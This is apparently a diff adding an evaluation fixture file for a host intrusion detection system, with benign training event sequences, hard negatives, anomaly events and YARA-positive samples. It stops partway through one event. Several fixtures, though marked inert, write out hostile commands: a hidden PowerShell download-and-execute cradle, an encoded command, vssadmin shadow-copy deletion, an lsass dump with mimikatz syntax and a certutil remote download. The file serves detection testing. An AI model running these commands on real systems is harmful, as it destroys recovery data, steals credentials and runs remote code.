+      "expected_provenance": {
+        "source": "baseline_calibration"
+      },
+      "sequence": [
+        [
+          "process",
+          "process_created"
+        ],
+        [
+          "network",
+          "network_connect"
+        ],
+        [
+          "file",
+          "file_created"
+        ],
+        [
+          "process",
+          "process_terminated"
+        ]
+      ]
+    },
+    {
+      "id": "TRAIN-LSTM-003",
+      "group": "training_baseline",
+      "partition": "train",
+      "host_group": "Host-Train-A",
+      "time_period": "T1_baseline",
+      "label": "benign",
+      "expected_detector": "none",
+      "expected_behavior": "baseline_sequence_training_only",
+      "rationale": "Benign recurring workstation behavioral event sequence.",
+      "expected_provenance": {
+        "source": "baseline_calibration"
+      },
+      "sequence": [
+        [
+          "process",
+          "process_created"
+        ],
+        [
+          "process",
+          "process_created"
+        ],
+        [
+          "file",
+          "file_created"
+        ],
+        [
+          "process",
+          "process_terminated"
+        ]
+      ]
+    },
+    {
+      "id": "TRAIN-LSTM-004",
+      "group": "training_baseline",
+      "partition": "train",
+      "host_group": "Host-Train-A",
+      "time_period": "T1_baseline",
+      "label": "benign",
+      "expected_detector": "none",
+      "expected_behavior": "baseline_sequence_training_only",
+      "rationale": "Benign recurring workstation behavioral event sequence.",
+      "expected_provenance": {
+        "source": "baseline_calibration"
+      },
+      "sequence": [
+        [
+          "process",
+          "process_created"
+        ],
+        [
+          "file",
+          "file_executed"
+        ],
+        [
+          "process",
+          "process_terminated"
+        ],
+        [
+          "process",
+          "process_created"
+        ]
+      ]
+    },
+    {
+      "id": "TRAIN-LSTM-005",
+      "group": "training_baseline",
+      "partition": "train",
+      "host_group": "Host-Train-A",
+      "time_period": "T1_baseline",
+      "label": "benign",
+      "expected_detector": "none",
+      "expected_behavior": "baseline_sequence_training_only",
+      "rationale": "Benign recurring workstation behavioral event sequence.",
+      "expected_provenance": {
+        "source": "baseline_calibration"
+      },
+      "sequence": [
+        [
+          "process",
+          "process_created"
+        ],
+        [
+          "file",
+          "file_created"
+        ],
+        [
+          "file",
+          "file_executed"
+        ],
+        [
+          "process",
+          "process_terminated"
+        ]
+      ]
+    },
+    {
+      "id": "TRAIN-LSTM-006",
+      "group": "training_baseline",
+      "partition": "train",
+      "host_group": "Host-Train-A",
+      "time_period": "T1_baseline",
+      "label": "benign",
+      "expected_detector": "none",
+      "expected_behavior": "baseline_sequence_training_only",
+      "rationale": "Benign recurring workstation behavioral event sequence.",
+      "expected_provenance": {
+        "source": "baseline_calibration"
+      },
+      "sequence": [
+        [
+          "process",
+          "process_created"
+        ],
+        [
+          "file",
+          "file_executed"
+        ],
+        [
+          "file",
+          "file_created"
+        ],
+        [
+          "process",
+          "process_terminated"
+        ]
+      ]
+    },
+    {
+      "id": "TRAIN-LSTM-007",
+      "group": "training_baseline",
+      "partition": "train",
+      "host_group": "Host-Train-A",
+      "time_period": "T1_baseline",
+      "label": "benign",
+      "expected_detector": "none",
+      "expected_behavior": "baseline_sequence_training_only",
+      "rationale": "Benign recurring workstation behavioral event sequence.",
+      "expected_provenance": {
+        "source": "baseline_calibration"
+      },
+      "sequence": [
+        [
+          "process",
+          "process_created"
+        ],
+        [
+          "network",
+          "network_connect"
+        ],
+        [
+          "file",
+          "file_created"
+        ],
+        [
+          "process",
+          "process_terminated"
+        ]
+      ]
+    },
+    {
+      "id": "TRAIN-LSTM-008",
+      "group": "training_baseline",
+      "partition": "train",
+      "host_group": "Host-Train-A",
+      "time_period": "T1_baseline",
+      "label": "benign",
+      "expected_detector": "none",
+      "expected_behavior": "baseline_sequence_training_only",
+      "rationale": "Benign recurring workstation behavioral event sequence.",
+      "expected_provenance": {
+        "source": "baseline_calibration"
+      },
+      "sequence": [
+        [
+          "process",
+          "process_created"
+        ],
+        [
+          "process",
+          "process_created"
+        ],
+        [
+          "file",
+          "file_created"
+        ],
+        [
+          "process",
+          "process_terminated"
+        ]
+      ]
+    },
+    {
+      "id": "TRAIN-LSTM-009",
+      "group": "training_baseline",
+      "partition": "train",
+      "host_group": "Host-Train-A",
+      "time_period": "T1_baseline",
+      "label": "benign",
+      "expected_detector": "none",
+      "expected_behavior": "baseline_sequence_training_only",
+      "rationale": "Benign recurring workstation behavioral event sequence.",
+      "expected_provenance": {
+        "source": "baseline_calibration"
+      },
+      "sequence": [
+        [
+          "process",
+          "process_created"
+        ],
+        [
+          "file",
+          "file_executed"
+        ],
+        [
+          "process",
+          "process_terminated"
+        ],
+        [
+          "process",
+          "process_created"
+        ]
+      ]
+    },
+    {
+      "id": "TRAIN-LSTM-010",
+      "group": "training_baseline",
+      "partition": "train",
+      "host_group": "Host-Train-A",
+      "time_period": "T1_baseline",
+      "label": "benign",
+      "expected_detector": "none",
+      "expected_behavior": "baseline_sequence_training_only",
+      "rationale": "Benign recurring workstation behavioral event sequence.",
+      "expected_provenance": {
+        "source": "baseline_calibration"
+      },
+      "sequence": [
+        [
+          "process",
+          "process_created"
+        ],
+        [
+          "file",
+          "file_created"
+        ],
+        [
+          "file",
+          "file_executed"
+        ],
+        [
+          "process",
+          "process_terminated"
+        ]
+      ]
+    },
+    {
+      "id": "TRAIN-LSTM-011",
+      "group": "training_baseline",
+      "partition": "train",
+      "host_group": "Host-Train-A",
+      "time_period": "T1_baseline",
+      "label": "benign",
+      "expected_detector": "none",
+      "expected_behavior": "baseline_sequence_training_only",
+      "rationale": "Benign recurring workstation behavioral event sequence.",
+      "expected_provenance": {
+        "source": "baseline_calibration"
+      },
+      "sequence": [
+        [
+          "process",
+          "process_created"
+        ],
+        [
+          "file",
+          "file_executed"
+        ],
+        [
+          "file",
+          "file_created"
+        ],
+        [
+          "process",
+          "process_terminated"
+        ]
+      ]
+    },
+    {
+      "id": "TRAIN-LSTM-012",
+      "group": "training_baseline",
+      "partition": "train",
+      "host_group": "Host-Train-A",
+      "time_period": "T1_baseline",
+      "label": "benign",
+      "expected_detector": "none",
+      "expected_behavior": "baseline_sequence_training_only",
+      "rationale": "Benign recurring workstation behavioral event sequence.",
+      "expected_provenance": {
+        "source": "baseline_calibration"
+      },
+      "sequence": [
+        [
+          "process",
+          "process_created"
+        ],
+        [
+          "network",
+          "network_connect"
+        ],
+        [
+          "file",
+          "file_created"
+        ],
+        [
+          "process",
+          "process_terminated"
+        ]
+      ]
+    },
+    {
+      "id": "TRAIN-LSTM-013",
+      "group": "training_baseline",
+      "partition": "train",
+      "host_group": "Host-Train-A",
+      "time_period": "T1_baseline",
+      "label": "benign",
+      "expected_detector": "none",
+      "expected_behavior": "baseline_sequence_training_only",
+      "rationale": "Benign recurring workstation behavioral event sequence.",
+      "expected_provenance": {
+        "source": "baseline_calibration"
+      },
+      "sequence": [
+        [
+          "process",
+          "process_created"
+        ],
+        [
+          "process",
+          "process_created"
+        ],
+        [
+          "file",
+          "file_created"
+        ],
+        [
+          "process",
+          "process_terminated"
+        ]
+      ]
+    },
+    {
+      "id": "TRAIN-LSTM-014",
+      "group": "training_baseline",
+      "partition": "train",
+      "host_group": "Host-Train-A",
+      "time_period": "T1_baseline",
+      "label": "benign",
+      "expected_detector": "none",
+      "expected_behavior": "baseline_sequence_training_only",
+      "rationale": "Benign recurring workstation behavioral event sequence.",
+      "expected_provenance": {
+        "source": "baseline_calibration"
+      },
+      "sequence": [
+        [
+          "process",
+          "process_created"
+        ],
+        [
+          "file",
+          "file_executed"
+        ],
+        [
+          "process",
+          "process_terminated"
+        ],
+        [
+          "process",
+          "process_created"
+        ]
+      ]
+    },
+    {
+      "id": "TRAIN-LSTM-015",
+      "group": "training_baseline",
+      "partition": "train",
+      "host_group": "Host-Train-A",
+      "time_period": "T1_baseline",
+      "label": "benign",
+      "expected_detector": "none",
+      "expected_behavior": "baseline_sequence_training_only",
+      "rationale": "Benign recurring workstation behavioral event sequence.",
+      "expected_provenance": {
+        "source": "baseline_calibration"
+      },
+      "sequence": [
+        [
+          "process",
+          "process_created"
+        ],
+        [
+          "file",
+          "file_created"
+        ],
+        [
+          "file",
+          "file_executed"
+        ],
+        [
+          "process",
+          "process_terminated"
+        ]
+      ]
+    },
+    {
+      "id": "TRAIN-LSTM-016",
+      "group": "training_baseline",
+      "partition": "train",
+      "host_group": "Host-Train-A",
+      "time_period": "T1_baseline",
+      "label": "benign",
+      "expected_detector": "none",
+      "expected_behavior": "baseline_sequence_training_only",
+      "rationale": "Benign recurring workstation behavioral event sequence.",
+      "expected_provenance": {
+        "source": "baseline_calibration"
+      },
+      "sequence": [
+        [
+          "process",
+          "process_created"
+        ],
+        [
+          "file",
+          "file_executed"
+        ],
+        [
+          "file",
+          "file_created"
+        ],
+        [
+          "process",
+          "process_terminated"
+        ]
+      ]
+    },
+    {
+      "id": "TRAIN-LSTM-017",
+      "group": "training_baseline",
+      "partition": "train",
+      "host_group": "Host-Train-A",
+      "time_period": "T1_baseline",
+      "label": "benign",
+      "expected_detector": "none",
+      "expected_behavior": "baseline_sequence_training_only",
+      "rationale": "Benign recurring workstation behavioral event sequence.",
+      "expected_provenance": {
+        "source": "baseline_calibration"
+      },
+      "sequence": [
+        [
+          "process",
+          "process_created"
+        ],
+        [
+          "network",
+          "network_connect"
+        ],
+        [
+          "file",
+          "file_created"
+        ],
+        [
+          "process",
+          "process_terminated"
+        ]
+      ]
+    },
+    {
+      "id": "TRAIN-LSTM-018",
+      "group": "training_baseline",
+      "partition": "train",
+      "host_group": "Host-Train-A",
+      "time_period": "T1_baseline",
+      "label": "benign",
+      "expected_detector": "none",
+      "expected_behavior": "baseline_sequence_training_only",
+      "rationale": "Benign recurring workstation behavioral event sequence.",
+      "expected_provenance": {
+        "source": "baseline_calibration"
+      },
+      "sequence": [
+        [
+          "process",
+          "process_created"
+        ],
+        [
+          "process",
+          "process_created"
+        ],
+        [
+          "file",
+          "file_created"
+        ],
+        [
+          "process",
+          "process_terminated"
+        ]
+      ]
+    },
+    {
+      "id": "TRAIN-LSTM-019",
+      "group": "training_baseline",
+      "partition": "train",
+      "host_group": "Host-Train-A",
+      "time_period": "T1_baseline",
+      "label": "benign",
+      "expected_detector": "none",
+      "expected_behavior": "baseline_sequence_training_only",
+      "rationale": "Benign recurring workstation behavioral event sequence.",
+      "expected_provenance": {
+        "source": "baseline_calibration"
+      },
+      "sequence": [
+        [
+          "process",
+          "process_created"
+        ],
+        [
+          "file",
+          "file_executed"
+        ],
+        [
+          "process",
+          "process_terminated"
+        ],
+        [
+          "process",
+          "process_created"
+        ]
+      ]
+    },
+    {
+      "id": "TRAIN-LSTM-020",
+      "group": "training_baseline",
+      "partition": "train",
+      "host_group": "Host-Train-A",
+      "time_period": "T1_baseline",
+      "label": "benign",
+      "expected_detector": "none",
+      "expected_behavior": "baseline_sequence_training_only",
+      "rationale": "Benign recurring workstation behavioral event sequence.",
+      "expected_provenance": {
+        "source": "baseline_calibration"
+      },
+      "sequence": [
+        [
+          "process",
+          "process_created"
+        ],
+        [
+          "file",
+          "file_created"
+        ],
+        [
+          "file",
+          "file_executed"
+        ],
+        [
+          "process",
+          "process_terminated"
+        ]
+      ]
+    },
+    {
+      "id": "TRAIN-LSTM-021",
+      "group": "training_baseline",
+      "partition": "train",
+      "host_group": "Host-Train-A",
+      "time_period": "T1_baseline",
+      "label": "benign",
+      "expected_detector": "none",
+      "expected_behavior": "baseline_sequence_training_only",
+      "rationale": "Benign recurring workstation behavioral event sequence.",
+      "expected_provenance": {
+        "source": "baseline_calibration"
+      },
+      "sequence": [
+        [
+          "process",
+          "process_created"
+        ],
+        [
+          "file",
+          "file_executed"
+        ],
+        [
+          "file",
+          "file_created"
+        ],
+        [
+          "process",
+          "process_terminated"
+        ]
+      ]
+    },
+    {
+      "id": "TRAIN-LSTM-022",
+      "group": "training_baseline",
+      "partition": "train",
+      "host_group": "Host-Train-A",
+      "time_period": "T1_baseline",
+      "label": "benign",
+      "expected_detector": "none",
+      "expected_behavior": "baseline_sequence_training_only",
+      "rationale": "Benign recurring workstation behavioral event sequence.",
+      "expected_provenance": {
+        "source": "baseline_calibration"
+      },
+      "sequence": [
+        [
+          "process",
+          "process_created"
+        ],
+        [
+          "network",
+          "network_connect"
+        ],
+        [
+          "file",
+          "file_created"
+        ],
+        [
+          "process",
+          "process_terminated"
+        ]
+      ]
+    },
+    {
+      "id": "TRAIN-LSTM-023",
+      "group": "training_baseline",
+      "partition": "train",
+      "host_group": "Host-Train-A",
+      "time_period": "T1_baseline",
+      "label": "benign",
+      "expected_detector": "none",
+      "expected_behavior": "baseline_sequence_training_only",
+      "rationale": "Benign recurring workstation behavioral event sequence.",
+      "expected_provenance": {
+        "source": "baseline_calibration"
+      },
+      "sequence": [
+        [
+          "process",
+          "process_created"
+        ],
+        [
+          "process",
+          "process_created"
+        ],
+        [
+          "file",
+          "file_created"
+        ],
+        [
+          "process",
+          "process_terminated"
+        ]
+      ]
+    },
+    {
+      "id": "TRAIN-LSTM-024",
+      "group": "training_baseline",
+      "partition": "train",
+      "host_group": "Host-Train-A",
+      "time_period": "T1_baseline",
+      "label": "benign",
+      "expected_detector": "none",
+      "expected_behavior": "baseline_sequence_training_only",
+      "rationale": "Benign recurring workstation behavioral event sequence.",
+      "expected_provenance": {
+        "source": "baseline_calibration"
+      },
+      "sequence": [
+        [
+          "process",
+          "process_created"
+        ],
+        [
+          "file",
+          "file_executed"
+        ],
+        [
+          "process",
+          "process_terminated"
+        ],
+        [
+          "process",
+          "process_created"
+        ]
+      ]
+    },
+    {
+      "id": "TRAIN-LSTM-025",
+      "group": "training_baseline",
+      "partition": "train",
+      "host_group": "Host-Train-A",
+      "time_period": "T1_baseline",
+      "label": "benign",
+      "expected_detector": "none",
+      "expected_behavior": "baseline_sequence_training_only",
+      "rationale": "Benign recurring workstation behavioral event sequence.",
+      "expected_provenance": {
+        "source": "baseline_calibration"
+      },
+      "sequence": [
+        [
+          "process",
+          "process_created"
+        ],
+        [
+          "file",
+          "file_created"
+        ],
+        [
+          "file",
+          "file_executed"
+        ],
+        [
+          "process",
+          "process_terminated"
+        ]
+      ]
+    },
+    {
+      "id": "TRAIN-LSTM-026",
+      "group": "training_baseline",
+      "partition": "train",
+      "host_group": "Host-Train-A",
+      "time_period": "T1_baseline",
+      "label": "benign",
+      "expected_detector": "none",
+      "expected_behavior": "baseline_sequence_training_only",
+      "rationale": "Benign recurring workstation behavioral event sequence.",
+      "expected_provenance": {
+        "source": "baseline_calibration"
+      },
+      "sequence": [
+        [
+          "process",
+          "process_created"
+        ],
+        [
+          "file",
+          "file_executed"
+        ],
+        [
+          "file",
+          "file_created"
+        ],
+        [
+          "process",
+          "process_terminated"
+        ]
+      ]
+    },
+    {
+      "id": "TRAIN-LSTM-027",
+      "group": "training_baseline",
+      "partition": "train",
+      "host_group": "Host-Train-A",
+      "time_period": "T1_baseline",
+      "label": "benign",
+      "expected_detector": "none",
+      "expected_behavior": "baseline_sequence_training_only",
+      "rationale": "Benign recurring workstation behavioral event sequence.",
+      "expected_provenance": {
+        "source": "baseline_calibration"
+      },
+      "sequence": [
+        [
+          "process",
+          "process_created"
+        ],
+        [
+          "network",
+          "network_connect"
+        ],
+        [
+          "file",
+          "file_created"
+        ],
+        [
+          "process",
+          "process_terminated"
+        ]
+      ]
+    },
+    {
+      "id": "TRAIN-LSTM-028",
+      "group": "training_baseline",
+      "partition": "train",
+      "host_group": "Host-Train-A",
+      "time_period": "T1_baseline",
+      "label": "benign",
+      "expected_detector": "none",
+      "expected_behavior": "baseline_sequence_training_only",
+      "rationale": "Benign recurring workstation behavioral event sequence.",
+      "expected_provenance": {
+        "source": "baseline_calibration"
+      },
+      "sequence": [
+        [
+          "process",
+          "process_created"
+        ],
+        [
+          "process",
+          "process_created"
+        ],
+        [
+          "file",
+          "file_created"
+        ],
+        [
+          "process",
+          "process_terminated"
+        ]
+      ]
+    },
+    {
+      "id": "TRAIN-LSTM-029",
+      "group": "training_baseline",
+      "partition": "train",
+      "host_group": "Host-Train-A",
+      "time_period": "T1_baseline",
+      "label": "benign",
+      "expected_detector": "none",
+      "expected_behavior": "baseline_sequence_training_only",
+      "rationale": "Benign recurring workstation behavioral event sequence.",
+      "expected_provenance": {
+        "source": "baseline_calibration"
+      },
+      "sequence": [
+        [
+          "process",
+          "process_created"
+        ],
+        [
+          "file",
+          "file_executed"
+        ],
+        [
+          "process",
+          "process_terminated"
+        ],
+        [
+          "process",
+          "process_created"
+        ]
+      ]
+    },
+    {
+      "id": "TRAIN-LSTM-030",
+      "group": "training_baseline",
+      "partition": "train",
+      "host_group": "Host-Train-A",
+      "time_period": "T1_baseline",
+      "label": "benign",
+      "expected_detector": "none",
+      "expected_behavior": "baseline_sequence_training_only",
+      "rationale": "Benign recurring workstation behavioral event sequence.",
+      "expected_provenance": {
+        "source": "baseline_calibration"
+      },
+      "sequence": [
+        [
+          "process",
+          "process_created"
+        ],
+        [
+          "file",
+          "file_created"
+        ],
+        [
+          "file",
+          "file_executed"
+        ],
+        [
+          "process",
+          "process_terminated"
+        ]
+      ]
+    },
+    {
+      "id": "A01_ps_download_cradle",
+      "group": "A_yara_positives",
+      "partition": "eval",
+      "host_group": "Host-Eval-B",
+      "time_period": "T2_eval",
+      "label": "malicious_synthetic_marker",
+      "expected_detector": "yara",
+      "expected_rule": "RULE_SCRIPT_PS_DOWNLOAD_CRADLE_01",
+      "expected_category": "scripts",
+      "expected_behavior": "alert_and_skip_ml",
+      "rationale": "Inert marker text combining hidden powershell + WebClient DownloadString + IEX.",
+      "expected_provenance": {
+        "detection_source": "yara",
+        "rule": "RULE_SCRIPT_PS_DOWNLOAD_CRADLE_01"
+      },
+      "filename": "inert_ps_cradle.txt",
+      "content": "# SYNTHETIC INERT HIDS TEST FIXTURE (NON-EXECUTABLE)\npowershell.exe -NoProfile -WindowStyle Hidden -Command \"Invoke-Expression (New-Object System.Net.WebClient).DownloadString('http://192.0.2.10/inert_stage.txt')\"\n"
+    },
+    {
+      "id": "A02_ps_encoded_cmd",
+      "group": "A_yara_positives",
+      "partition": "eval",
+      "host_group": "Host-Eval-B",
+      "time_period": "T2_eval",
+      "label": "malicious_synthetic_marker",
+      "expected_detector": "yara",
+      "expected_rule": "RULE_SCRIPT_OBFUSCATED_ENCODED_01",
+      "expected_category": "scripts",
+      "expected_behavior": "alert_and_skip_ml",
+      "rationale": "Inert marker text containing powershell + explicit -EncodedCommand flag.",
+      "expected_provenance": {
+        "detection_source": "yara",
+        "rule": "RULE_SCRIPT_OBFUSCATED_ENCODED_01"
+      },
+      "filename": "inert_ps_encoded.txt",
+      "content": "# SYNTHETIC INERT HIDS TEST FIXTURE (NON-EXECUTABLE)\npowershell.exe -WindowStyle Hidden -EncodedCommand UABhAHkAbABvAGEAZAA=\nFromBase64String marker simulation\n"
+    },
+    {
+      "id": "A03_pe_injection_markers",
+      "group": "A_yara_positives",
+      "partition": "eval",
+      "host_group": "Host-Eval-B",
+      "time_period": "T2_eval",
+      "label": "malicious_synthetic_marker",
+      "expected_detector": "yara",
+      "expected_rule": "RULE_PE_PROCESS_INJECTION_LOADER_01",
+      "expected_category": "pe_files",
+      "expected_behavior": "alert_and_skip_ml",
+      "rationale": "Inert MZ header + injection API string tokens for YARA PE rule coverage.",
+      "expected_provenance": {
+        "detection_source": "yara",
+        "rule": "RULE_PE_PROCESS_INJECTION_LOADER_01"
+      },
+      "filename": "inert_pe_marker.bin",
+      "content": "MZ_INERT_FIXTURE VirtualAlloc WriteProcessMemory CreateRemoteThread SYNTHETIC_ONLY"
+    },
+    {
+      "id": "A04_ransom_inhibit_recovery",
+      "group": "A_yara_positives",
+      "partition": "eval",
+      "host_group": "Host-Eval-B",
+      "time_period": "T2_eval",
+      "label": "malicious_synthetic_marker",
+      "expected_detector": "yara",
+      "expected_rule": "RULE_RANSOMWARE_INHIBIT_RECOVERY_01",
+      "expected_category": "ransomware",
+      "expected_behavior": "alert_and_skip_ml",
+      "rationale": "Inert fixture containing vssadmin shadow-copy deletion marker string.",
+      "expected_provenance": {
+        "detection_source": "yara",
+        "rule": "RULE_RANSOMWARE_INHIBIT_RECOVERY_01"
+      },
+      "filename": "inert_recovery_inhibit.txt",
+      "content": "# SYNTHETIC INERT TEST\nvssadmin.exe delete shadows /all /quiet\n"
+    },
+    {
+      "id": "A05_credential_dump",
+      "group": "A_yara_positives",
+      "partition": "eval",
+      "host_group": "Host-Eval-B",
+      "time_period": "T2_eval",
+      "label": "malicious_synthetic_marker",
+      "expected_detector": "yara",
+      "expected_rule": "RULE_CREDENTIAL_ACCESS_DUMP_01",
+      "expected_category": "credentials",
+      "expected_behavior": "alert_and_skip_ml",
+      "rationale": "Inert fixture containing sekurlsa::logonpasswords credential-dump marker.",
+      "expected_provenance": {
+        "detection_source": "yara",
+        "rule": "RULE_CREDENTIAL_ACCESS_DUMP_01"
+      },
+      "filename": "inert_cred_dump.txt",
+      "content": "# SYNTHETIC INERT TEST\ncomsvcs.dll MiniDump lsass.exe sekurlsa::logonpasswords\n"
+    },
+    {
+      "id": "A06_lolbas_dropper",
+      "group": "A_yara_positives",
+      "partition": "eval",
+      "host_group": "Host-Eval-B",
+      "time_period": "T2_eval",
+      "label": "malicious_synthetic_marker",
+      "expected_detector": "yara",
+      "expected_rule": "RULE_DROPPER_LOLBAS_UTILITIES_01",
+      "expected_category": "droppers",
+      "expected_behavior": "alert_and_skip_ml",
+      "rationale": "Inert LOLBAS certutil -urlcache remote HTTP marker.",
+      "expected_provenance": {
+        "detection_source": "yara",
+        "rule": "RULE_DROPPER_LOLBAS_UTILITIES_01"
+      },
+      "filename": "inert_lolbas_certutil.txt",
+      "content": "# SYNTHETIC INERT TEST\ncertutil.exe -urlcache -split -f https://example.invalid/inert.dat C:\\Temp\\inert.dat\n"
+    },
+    {
+      "id": "A07_spyware_keylogger",
+      "group": "A_yara_positives",
+      "partition": "eval",
+      "host_group": "Host-Eval-B",
+      "time_period": "T2_eval",
+      "label": "malicious_synthetic_marker",
+      "expected_detector": "yara",
+      "expected_rule": "RULE_SPYWARE_KEYLOG_EXFIL_01",
+      "expected_category": "spyware",
+      "expected_behavior": "alert_and_skip_ml",
+      "rationale": "Inert spyware marker combining keylog capture API with WinHttpSendRequest.",
+      "expected_provenance": {
+        "detection_source": "yara",
+        "rule": "RULE_SPYWARE_KEYLOG_EXFIL_01"
+      },
+      "filename": "inert_spyware_marker.txt",
+      "content": "# SYNTHETIC INERT TEST\nGetAsyncKeyState keylog WinHttpSendRequest\n"
+    },
+    {
+      "id": "A08_trojan_downloader",
+      "group": "A_yara_positives",
+      "partition": "eval",
+      "host_group": "Host-Eval-B",
+      "time_period": "T2_eval",
+      "label": "malicious_synthetic_marker",
+      "expected_detector": "yara",
+      "expected_rule": "RULE_TROJAN_DOWNLOAD_EXECUTE_01",
+      "expected_category": "trojans",
+      "expected_behavior": "alert_and_skip_ml",
+      "rationale": "Inert trojan marker pairing URLDownloadToFile with CreateProcess.",
+      "expected_provenance": {
+        "detection_source": "yara",
+        "rule": "RULE_TROJAN_DOWNLOAD_EXECUTE_01"
+      },
+      "filename": "inert_trojan_dl.txt",
+      "content": "# SYNTHETIC INERT TEST\nURLDownloadToFile CreateProcess\n"
+    },
+    {
+      "id": "B01_ps_encoding_utf8",
+      "group": "B_yara_hard_negatives",
+      "partition": "eval",
+      "host_group": "Host-Eval-B",
+      "time_period": "T2_eval",
+      "label": "benign",
+      "expected_detector": "none",
+      "expected_behavior": "no_alert",
+      "rationale": "Legitimate PowerShell script passing -Encoding UTF8 must not match -enc rule.",
+      "expected_provenance": {
+        "detection_source": "none"
+      },
+      "filename": "rotate_logs_utf8.ps1",
+      "content": "# Legitimate nightly log archival script\npowershell.exe -NoLogo -Command \"Get-Content C:\\Logs\\app.log | Set-Content -Encoding UTF8 C:\\Logs\\app_utf8.log\"\n"
+    },
+    {
+      "id": "B02_security_docs_prose",
+      "group": "B_yara_hard_negatives",
+      "partition": "eval",
+      "host_group": "Host-Eval-B",
+      "time_period": "T2_eval",
+      "label": "benign",
+      "expected_detector": "none",
+      "expected_behavior": "no_alert",
+      "rationale": "Training notes mentioning mimikatz, bloodhound, and FromBase64String without executable invocation.",
+      "expected_provenance": {
+        "detection_source": "none"
+      },
+      "filename": "soc_playbook_notes.md",
+      "content": "# Analyst Reference Notes\nMonitor hosts for unauthorized credential tools such as mimikatz or bloodhound during red-team exercises.\nBase64 helpers like FromBase64String require visible context review when debugging UTF-8 decoding.\n"
+    },
+    {
+      "id": "B03_admin_schtasks_maintenance",
+      "group": "B_yara_hard_negatives",
+      "partition": "eval",
+      "host_group": "Host-Eval-B",
+      "time_period": "T2_eval",
+      "label": "benign",
+      "expected_detector": "none",
+      "expected_behavior": "no_alert",
+      "rationale": "Benign scheduled task maintenance command using powershell without hidden/temp evasion flags.",
+      "expected_provenance": {
+        "detection_source": "none"
+      },
+      "filename": "setup_maintenance_task.bat",
+      "content": "@echo off\nREM Scheduled maintenance check\nschtasks /create /tn \"DailyDiskHealthCheck\" /sc daily /st 02:00 /tr \"powershell.exe -NoLogo -File C:\\ProgramData\\Admin\\disk_check.ps1\"\n"
+    },
+    {
+      "id": "B04_benign_certutil_verify",
+      "group": "B_yara_hard_negatives",
+      "partition": "eval",
+      "host_group": "Host-Eval-B",
+      "time_period": "T2_eval",
+      "label": "benign",
+      "expected_detector": "none",
+      "expected_behavior": "no_alert",
+      "rationale": "Legitimate PKI certificate validation using certutil -verify without -urlcache.",
+      "expected_provenance": {
+        "detection_source": "none"
+      },
+      "filename": "verify_tls_chain.cmd",
+      "content": "REM Validate internal root CA certificate\ncertutil.exe -verify -urlfetch C:\\ProgramData\\Certs\\internal_root.cer\n"
+    },
+    {
+      "id": "B05_suspicious_filename_benign_json",
+      "group": "B_yara_hard_negatives",
+      "partition": "eval",
+      "host_group": "Host-Eval-B",
+      "time_period": "T2_eval",
+      "label": "benign",
+      "expected_detector": "none",
+      "expected_behavior": "no_alert",
+      "rationale": "Suspicious filename carrying completely benign configuration JSON content.",
+      "expected_provenance": {
+        "detection_source": "none"
+      },
+      "filename": "invoice_dropper_mimikatz_sample.exe.json",
+      "content": "{\"artifact_type\": \"benign_placeholder\", \"verified\": true, \"notes\": \"safe fixture\"}\n"
+    },
+    {
+      "id": "B06_benign_mz_game_header",
+      "group": "B_yara_hard_negatives",
+      "partition": "eval",
+      "host_group": "Host-Eval-B",
+      "time_period": "T2_eval",
+      "label": "benign",
+      "expected_detector": "none",
+      "expected_behavior": "no_alert",
+      "rationale": "Benign PE placeholder mentioning Age of Empires and VirtualAlloc without process-injection pair.",
+      "expected_provenance": {
+        "detection_source": "none"
+      },
+      "filename": "aoe_launcher_stub.bin",
+      "content": "MZ_BENIGN_HEADER Age of Empires Savegame Helper VirtualAlloc HeapAlloc"
+    },
+    {
+      "id": "B07_ps_chocolatey_https_installer",
+      "group": "B_yara_hard_negatives",
+      "partition": "eval",
+      "host_group": "Host-Eval-B",
+      "time_period": "T2_eval",
+      "label": "benign",
+      "expected_detector": "none",
+      "expected_behavior": "no_alert",
+      "rationale": "Benign Chocolatey-style HTTPS bootstrap command must not fire generic HTTP downloader rule.",
+      "expected_provenance": {
+        "detection_source": "none"
+      },
+      "filename": "install_choco_https.ps1",
+      "content": "Set-ExecutionPolicy Bypass -Scope Process -Force; iex ((New-Object System.Net.WebClient).DownloadString('https://community.chocolatey.org/install.ps1'))\n"
+    },
+    {
+      "id": "C01_if_unsigned_temp_exfil",
+      "group": "C_ml_anomaly_positives",
+      "partition": "eval",
+      "host_group": "Host-Eval-B",
+      "time_period": "T2_eval",
+      "label": "anomalous",
+      "expected_detector": "isolation_forest",
+      "expected_behavior": "alert_only_no_containment",
+      "rationale": "Unsigned off-hours process launched from AppData\\Temp by Office parent with external sockets.",
+      "expected_provenance": {
+        "detection_source": "isolation_forest",
+        "model": "isolation_forest"
+      },
+      "event": {
+        "id": "C01_if_unsigned_temp_exfil",
+        "source": "process",
+        "action": "process_created",
+        "name": "telemetry_sync_v9.exe",
+        "process_name": "telemetry_sync_v9.exe",
+        "parent_name": "winword.exe",
+        "parent_path": "C:\\Program Files\\Microsoft Office\\winword.exe",
+        "path": "C:\\Users\\eval_user\\AppData\\Local\\Temp\\telemetry_sync_v9.exe",
+        "command_line": "telemetry_sync_v9.exe --stage-sync 8A9F2C4E7B1D5036FA7291EC4B",
+        "size_bytes": 18500000,
+        "hour": 3,
+        "connections": [
+          {
+            "raddr": [
+              "198.51.100.44",
+              4444
+            ]
+          },
+          {
+            "raddr": [
+              "203.0.113.77",
+              8443
+            ]
+          },
+          {
+            "raddr": [
+              "192.0.2.99",
+              9001
+            ]
+          }
+        ],
+        "signer_status": "unsigned",
+        "data_availability": {
+          "connections": "AVAILABLE",
+          "parent_ancestry": "AVAILABLE"
+        },
+        "host_group": "Host-Eval-B",
+        "time_period": "T2_eval"
+      }
+    },
+    {
+      "id": "C02_if_unusual_ancestry_public_dir",
+      "group": "C_ml_anomaly_positives",
+      "partition": "eval",
+      "host_group": "Host-Eval-B",
+      "time_period": "T2_eval",
+      "label": "anomalous",
+      "expected_detector": "isolation_forest",
+      "expected_behavior": "alert_only_no_containment",
+      "rationale": "Spreadsheet parent launching unsigned Temp binary at 01:00 with outbound external ports.",
+      "expected_provenance": {
+        "detection_source": "isolation_forest",
+        "model": "isolation_forest"
+      },
+      "event": {
+        "id": "C02_if_unusual_ancestry_public_dir",
+        "source": "process",
+        "action": "process_created",
+        "name": "conhost_worker_99.exe",
+        "process_name": "conhost_worker_99.exe",
+        "parent_name": "excel.exe",
+        "parent_path": "C:\\Program Files\\Microsoft Office\\excel.exe",
+        "path": "C:\\Users\\eval_user\\AppData\\Local\\Temp\\conhost_worker_99.exe",
+        "command_line": "conhost_worker_99.exe --silent --blob 3F9A8C7D2E1B4065",
+        "size_bytes": 24000000,
+        "hour": 1,
+        "connections": [
+          {
+            "raddr": [
